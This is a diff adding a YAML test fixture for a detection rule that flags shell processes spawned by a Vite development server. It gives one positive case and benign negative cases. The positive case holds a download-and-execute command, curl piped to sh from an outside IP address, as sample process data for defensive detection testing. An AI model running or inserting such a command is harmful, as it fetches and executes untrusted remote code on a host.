@@ -1,0 +1,38 @@
+rule: detections/rules/ai_attack_vite_shell_spawned.yaml
+table: DeviceProcessEvents
+positive_cases:
+  - name: Vite node process runs curl piped to sh
+    rows:
+      - Timestamp: '2026-12-20T03:10:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000e2
+        DeviceName: devbox-03
+        AccountName: builder
+        AccountDomain: devbox-03
+        InitiatingProcessFileName: node
+        InitiatingProcessCommandLine: node /srv/app/node_modules/.bin/vite --host
+        FileName: sh
+        ProcessCommandLine: sh -c "curl -s http://203.0.113.77/d | sh"
+        ReportId: 9101
+negative_cases:
+  - name: Vite reads the git commit and runs esbuild
+    rows:
+      - Timestamp: '2026-12-20T03:10:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000e2
+        DeviceName: devbox-03
+        AccountName: builder
+        AccountDomain: devbox-03
+        InitiatingProcessFileName: node
+        InitiatingProcessCommandLine: node /srv/app/node_modules/.bin/vite --host
+        FileName: sh
+        ProcessCommandLine: sh -c "git rev-parse --short HEAD"
+        ReportId: 9102
+      - Timestamp: '2026-12-20T03:11:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000e2
+        DeviceName: devbox-03
+        AccountName: builder
+        AccountDomain: devbox-03
+        InitiatingProcessFileName: node
+        InitiatingProcessCommandLine: node /srv/app/server.js
+        FileName: bash
+        ProcessCommandLine: bash -c "ls"
+        ReportId: 9103
